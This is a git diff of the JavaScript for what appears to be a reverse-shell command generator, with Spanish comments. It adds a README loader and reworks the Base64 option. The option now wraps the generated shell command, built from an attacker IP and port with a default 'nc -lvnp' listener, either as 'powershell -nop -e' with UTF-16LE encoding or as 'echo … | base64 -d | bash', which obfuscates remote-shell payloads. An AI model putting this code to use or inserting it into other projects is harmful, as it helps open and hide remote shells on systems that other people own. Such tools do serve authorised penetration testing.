@@ -35,6 +35,45 @@ document.addEventListener("DOMContentLoaded", () => {
     return String(tpl).replace(/\{(\w+)\}/g, (m, k) => (k in vars ? vars[k] : m));
   }
 
+  // Codifica un script en Base64 UTF-16LE para `powershell -EncodedCommand`.
+  function toPsEncoded(script) {
+    let bin = '';
+    for (let i = 0; i < script.length; i++) {
+      const code = script.charCodeAt(i);
+      bin += String.fromCharCode(code & 0xff, (code >> 8) & 0xff);
+    }
+    return btoa(bin);
+  }
+
+  // ===========================================================================
+  // README (modal de la portada): se carga y renderiza una sola vez al abrir
+  // ===========================================================================
+  const readmeModal = document.getElementById('readmeModal');
+  if (readmeModal) {
+    const readmeContent = document.getElementById('readme-content');
+    let readmeLoaded = false;
+
+    readmeModal.addEventListener('show.bs.modal', async () => {
+      if (readmeLoaded || !readmeContent) return;
+      readmeLoaded = true;
+      try {
+        const res = await fetch('./README.md');
+        if (!res.ok) throw new Error(`HTTP ${res.status}`);
+        const text = await res.text();
+        readmeContent.innerHTML = (typeof marked !== 'undefined')
+          ? marked.parse(text)
+          : `<pre class="readme-raw">${escapeHtml(text)}</pre>`;
+      } catch (err) {
+        readmeLoaded = false; // permite reintentar en la próxima apertura
+        readmeContent.innerHTML =
+          '<div class="alert alert-warning font-monospace mb-0">' +
+          '⚠️ No se pudo cargar el README.md. ' +
+          'Sirve la herramienta por HTTP (no <code>file://</code>) o ábrelo en GitHub.<br>' +
+          `<small>${escapeHtml(err.message)}</small></div>`;
+      }
+    });
+  }
+
   // ===========================================================================
   // HISTORIAL
   // ===========================================================================
@@ -318,11 +357,17 @@ document.addEventListener("DOMContentLoaded", () => {
       let command = fillTemplate(shell.payload, { ip, port });
       const listener = fillTemplate(shell.listener || "nc -lvnp {port}", { ip, port });
 
-      // Base64 (útil para `echo ... | base64 -d | bash`). Se aplica al comando completo.
+      // Base64. En PowerShell -> -EncodedCommand (UTF-16LE); en el resto,
+      // `echo ... | base64 -d | bash` (comandos de una línea ejecutables en bash).
       if (rsBase64 && rsBase64.checked) {
         try {
-          const b64 = btoa(unescape(encodeURIComponent(command)));
-          command = `echo ${b64} | base64 -d | bash`;
+          if (activeShellKey() === 'powershell' && shell.psScript) {
+            const enc = toPsEncoded(fillTemplate(shell.psScript, { ip, port }));
+            command = `powershell -nop -e ${enc}`;
+          } else {
+            const b64 = btoa(unescape(encodeURIComponent(command)));
+            command = `echo ${b64} | base64 -d | bash`;
+          }
         } catch (e) { /* si falla, se deja el comando tal cual */ }
       }
       // URL-encode sobre el comando completo (para meterlo en una URL/parámetro web).
